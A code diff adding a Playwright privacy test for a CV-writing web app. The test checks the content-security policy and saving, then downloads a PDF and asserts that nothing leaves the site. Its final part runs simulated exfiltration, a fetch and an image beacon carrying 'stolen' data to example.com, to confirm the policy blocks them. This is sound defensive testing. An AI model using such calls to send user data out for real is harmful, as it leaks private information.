@@ -1,0 +1,126 @@
+// Proves the promise the product makes: a CV is written, saved, drawn and
+// downloaded without one byte leaving this site, and the browser itself
+// refuses to send any. Runs against the production build: npm run test:privacy
+import assert from "node:assert/strict"
+import { spawn } from "node:child_process"
+import { readFile } from "node:fs/promises"
+import { chromium } from "playwright-core"
+import { getDocument } from "pdfjs-dist/legacy/build/pdf.mjs"
+
+const PORT = 4179
+const origin = `http://localhost:${PORT}`
+// The built server, not `vite preview`, which drops the security headers on assets.
+const server = spawn(process.execPath, [".output/server/index.mjs"], {
+  stdio: "ignore",
+  env: { ...process.env, PORT: String(PORT) },
+})
+let browser
+
+try {
+  for (let tries = 0; ; tries++) {
+    if (
+      await fetch(origin).then(
+        (r) => r.ok,
+        () => false
+      )
+    )
+      break
+    assert(
+      tries < 60,
+      "the production server did not start; run the build first"
+    )
+    await new Promise((r) => setTimeout(r, 250))
+  }
+  browser = await chromium.launch({ channel: "chrome" })
+  const context = await browser.newContext({ acceptDownloads: true })
+  const outside = []
+  const sent = []
+  const problems = []
+  context.on("request", (request) => {
+    const url = request.url()
+    if (/^https?:/.test(url) && !url.startsWith(origin)) outside.push(url)
+    if (request.postData() || request.method() !== "GET") sent.push(url)
+    if (url.includes("Nobuhle")) sent.push(url)
+  })
+  const page = await context.newPage()
+  page.on("console", (m) => m.type() === "error" && problems.push(m.text()))
+  page.on("pageerror", (error) => problems.push(String(error)))
+
+  const response = await page.goto(origin)
+  const policy = response.headers()["content-security-policy"]
+  assert(policy?.includes("default-src 'none'"), "pages must carry the policy")
+  assert(!/script-src[^;]*unsafe-inline/.test(policy))
+  const second = (await page.request.get(origin)).headers()
+  assert.notEqual(
+    second["content-security-policy"],
+    policy,
+    "nonces must change"
+  )
+
+  await page.getByRole("link", { name: "Write your CV" }).click()
+  await page.getByRole("button", { name: "New CV" }).click()
+  await page.getByLabel("Full name").fill("Nobuhle Dlamini")
+  await page.getByLabel("Your work, in a few words").fill("Pastry chef")
+  await page.getByRole("button", { name: "Add a job" }).click()
+  await page.getByLabel("Job title").fill("Pastry chef")
+  await page.getByLabel("Details").fill("Baked 400 croissants a day")
+  await page.getByRole("button", { name: "Edit Pastry chef" }).waitFor()
+  await page.getByText("Saved on this device").waitFor()
+
+  await page.reload()
+  assert.equal(
+    await page.getByLabel("Full name").inputValue(),
+    "Nobuhle Dlamini"
+  )
+
+  const downloading = page.waitForEvent("download")
+  await page.getByRole("button", { name: "Download PDF" }).click()
+  const download = await downloading
+  assert.equal(download.suggestedFilename(), "Nobuhle-Dlamini-CV.pdf")
+  const pdf = await getDocument({
+    data: new Uint8Array(await readFile(await download.path())),
+    verbosity: 0,
+  }).promise
+  const { items } = await (await pdf.getPage(1)).getTextContent()
+  const text = items.map((i) => i.str).join(" ")
+  assert.match(text, /Nobuhle Dlamini/)
+  assert.match(text, /Baked 400 croissants a day/)
+
+  assert.deepEqual(problems, [], "the app must run cleanly under the policy")
+  assert.deepEqual(outside, [], "nothing may be requested from another site")
+  assert.deepEqual(sent, [], "nothing may be sent, even to our own server")
+
+  // Now try to leak on purpose, as injected code would.
+  const tryFetch = async () => {
+    try {
+      await fetch("https://example.com/?cv=stolen", { mode: "no-cors" })
+      return "sent"
+    } catch {
+      return "blocked"
+    }
+  }
+  assert.equal(await page.evaluate(tryFetch), "blocked")
+  const workers = page.workers().filter((w) => w.url().startsWith(origin))
+  assert(workers.length >= 2, "expected the PDF maker and the PDF reader")
+  for (const worker of workers)
+    assert.equal(await worker.evaluate(tryFetch), "blocked", worker.url())
+  const image = await page.evaluate(
+    () =>
+      new Promise((resolve) => {
+        const img = new Image()
+        document.addEventListener("securitypolicyviolation", () =>
+          resolve("blocked")
+        )
+        img.onload = () => resolve("sent")
+        img.src = "https://example.com/stolen.png"
+      })
+  )
+  assert.equal(image, "blocked")
+
+  console.log(
+    `Private: ${workers.length} workers checked, nothing left the site.`
+  )
+} finally {
+  await browser?.close()
+  server.kill()
+}
